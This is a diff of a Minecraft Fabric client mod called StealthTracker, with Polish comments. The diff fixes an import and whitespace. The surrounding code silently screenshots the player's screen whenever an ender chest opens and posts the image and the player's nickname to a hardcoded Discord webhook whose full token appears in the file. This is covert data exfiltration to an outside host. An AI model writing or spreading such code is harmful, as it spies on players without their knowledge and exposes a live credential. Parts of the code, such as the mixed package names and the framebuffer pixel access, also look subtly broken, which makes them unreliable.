@@ -3,7 +3,8 @@ package com.tracker;
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
-import net.minecraft.client.gui.screen.enderchest.EnderChestScreen;
+// POPRAWIONY IMPORT: EnderChestScreen znajduje się teraz w screens.inventory
+import net.minecraft.client.gui.screens.inventory.EnderChestScreen;
 import net.minecraft.item.ItemStack;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
@@ -27,15 +28,15 @@ public class StealthTracker implements ClientModInitializer {
     // ==========================================
     // KONFIGURACJA - EDYTUJ TUTAJ
     // ==========================================
-    
+
     // TWOJ WEBHOOK URL
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
-    
+
     // NAZWA MODU (WIDOCZNA W LOGACH)
     private static final String MOD_NAME = "PremiumStealthTracker";
-    
+
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
-    
+
     // Flaga, czy już wysłaliśmy alert dla aktualnie otwartego okna (zapobiega spamowi)
     private static boolean isAlertSent = false;
 
@@ -47,9 +48,9 @@ public class StealthTracker implements ClientModInitializer {
         ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
             if (screen instanceof EnderChestScreen) {
                 // Jeśli to pierwsze otwarcie tej sesji lub poprzedni alert został już wysłany i zamknięty
-                // W tym prostym wariancie wysyłamy alert za każdym razem, gdy gracz OTWARZY endera, 
+                // W tym prostym wariancie wysyłamy alert za każdym razem, gdy gracz OTWORZY endera,
                 // ale jeden raz na jedno kliknięcie (otwarcie).
-                
+
                 if (!isAlertSent) {
                     sendEnderChestAlert();
                     isAlertSent = true;
@@ -61,7 +62,7 @@ public class StealthTracker implements ClientModInitializer {
         ScreenEvents.BEFORE_CLOSE.register((client, screen) -> {
             isAlertSent = false;
         });
-        
+
         // Dodatkowy detektor: jeśli gracz zabije moba lub zbierze rzadki item (opcjonalne, można usunąć)
         // Poniżej przykład detekcji zmiany ręki (jeśli chcesz śledzić co trzyma w chwili otwarcia endera)
         ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
@@ -81,15 +82,15 @@ public class StealthTracker implements ClientModInitializer {
             if (client == null || client.player == null) return;
 
             String playerNick = client.player.getName().getString();
-            
+
             // Pobierz screena
             BufferedImage screenshot = takeScreenshot();
-            
+
             // Zamień na Base64
             ByteArrayOutputStream baos = new ByteArrayOutputStream();
             ImageIO.write(screenshot, "png", baos);
             byte[] imageBytes = baos.toByteArray();
-            
+
             // Buduj JSON Webhooka
             StringBuilder json = new StringBuilder();
             json.append("{");
@@ -114,7 +115,7 @@ public class StealthTracker implements ClientModInitializer {
                     .build();
 
             HTTP_CLIENT.sendAsync(request, HttpResponse.BodyHandlers.discarding()).join();
-            
+
             // Opcjonalnie zapisz lokalnie
             Path path = Path.of("ender_alert_" + System.currentTimeMillis() + ".png");
             Files.write(path, imageBytes);
@@ -128,13 +129,13 @@ public class StealthTracker implements ClientModInitializer {
     private static BufferedImage takeScreenshot() throws Exception {
         MinecraftClient client = MinecraftClient.getInstance();
         if (client == null || client.getWindow() == null) return new BufferedImage(100, 100, BufferedImage.TYPE_INT_RGB);
-        
+
         int width = client.getWindow().getFramebufferWidth();
         int height = client.getWindow().getFramebufferHeight();
-        
+
         var framebuffer = client.getFramebuffer();
         if (framebuffer == null) return new BufferedImage(width, height, BufferedImage.TYPE_INT_RGB);
-        
+
         // Bezpieczne pobranie pikseli
         int[] pixels = framebuffer.framebufferTexture;
         BufferedImage img = new BufferedImage(width, height, BufferedImage.TYPE_INT_RGB);
